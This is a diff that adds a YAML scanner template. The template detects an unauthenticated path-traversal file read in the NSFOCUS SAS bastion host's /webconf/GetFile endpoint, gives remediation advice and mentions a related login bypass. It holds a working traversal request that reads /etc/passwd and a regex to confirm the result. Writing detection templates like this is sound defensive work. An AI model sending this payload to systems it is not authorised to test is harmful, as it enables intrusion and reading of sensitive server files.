@@ -1,0 +1,74 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0514
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /webconf/GetFile/index?path=../../../../../../../../../../../../../../etc/passwd
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 以路径穿越参数读取 /etc/passwd，验证文件接口是否过滤 path
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: match
+    Content: 'root:[x*]?:0:0:'
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: NSFOCUS
+Tech:
+  - nsfocus
+Tags:
+  - path-traversal
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 绿盟SAS堡垒机 webconf/GetFile 任意文件读取
+    Description: |-
+      绿盟 SAS 安全审计系统（堡垒机）的 /webconf/GetFile/index 接口未鉴权，path 参数
+      ../../ 路径穿越即可读取服务器任意文件（同链路还可配合 local_user.php 实现任意用户登录）。
+      （**文件内容判定**）：GET ?path=../../etc/passwd 响应命中 root:x:0:0: 即判定。
+      已知边界：open_basedir/反代规范化漏报；只读探测。
+    Solution: 升级绿盟 SAS 到官方修复版本；GetFile 接口对 path 白名单化；管理端不对外网开放。
+    AffectedProducts: 绿盟 SAS 安全审计系统（堡垒机）
+  en:
+    Name: NSFOCUS SAS webconf/GetFile Arbitrary File Read
+    Description: |-
+      The /webconf/GetFile/index endpoint of the NSFOCUS SAS audit system (bastion host) is
+      unauthenticated; ../ traversal in the path parameter reads arbitrary server files (the same chain also
+      enables arbitrary-user login via local_user.php).
+      Judgment basis (**file content judgment**): a GET ?path=../../etc/passwd response containing root:x:0:0:
+      confirms it.
+      Known limitations: open_basedir or proxy normalization causes misses; read-only probe.
+    Solution: Upgrade NSFOCUS SAS to the official fixed version; whitelist path in GetFile; keep the management interface off the public internet.
+    AffectedProducts: NSFOCUS SAS security audit system (bastion host)
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
